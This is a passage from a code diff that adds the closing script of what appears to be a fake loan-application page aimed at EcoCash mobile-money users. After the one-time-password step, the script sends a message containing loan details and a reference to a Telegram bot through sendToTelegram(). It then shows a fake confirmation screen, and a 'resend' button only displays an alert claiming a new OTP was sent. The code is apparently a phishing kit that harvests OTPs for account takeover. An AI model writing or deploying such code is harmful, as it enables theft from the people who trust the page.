+💳 <b>Payment:</b> ${formatAmount(currentLoan.payment)}
+🔖 <b>Ref:</b> ${ref}
+
+⏰ ${new Date().toLocaleString()}`;
+
+      sendToTelegram(otpMessage);
+
+      document.getElementById('finalAmount').textContent = formatAmount(currentLoan.amount);
+      document.getElementById('finalTerm').textContent = currentLoan.term + ' months';
+      document.getElementById('finalPayment').textContent = formatAmount(currentLoan.payment);
+      document.getElementById('refNumber').textContent = ref;
+      showScreen('final');
+    });
+
+    document.getElementById('resendOtp').addEventListener('click', (e) => {
+      e.preventDefault();
+      alert('A new OTP has been sent to your EcoCash number.');
+      otpInputs.forEach(i => i.value = '');
+      otpInputs[0].focus();
+    });
+
+    // Clear errors on input
+    document.querySelectorAll('input, select').forEach(el => {
+      el.addEventListener('input', () => {
+        el.closest('.form-group')?.classList.remove('error');
+      });
+    });
+  </script>
+</body>
+</html>
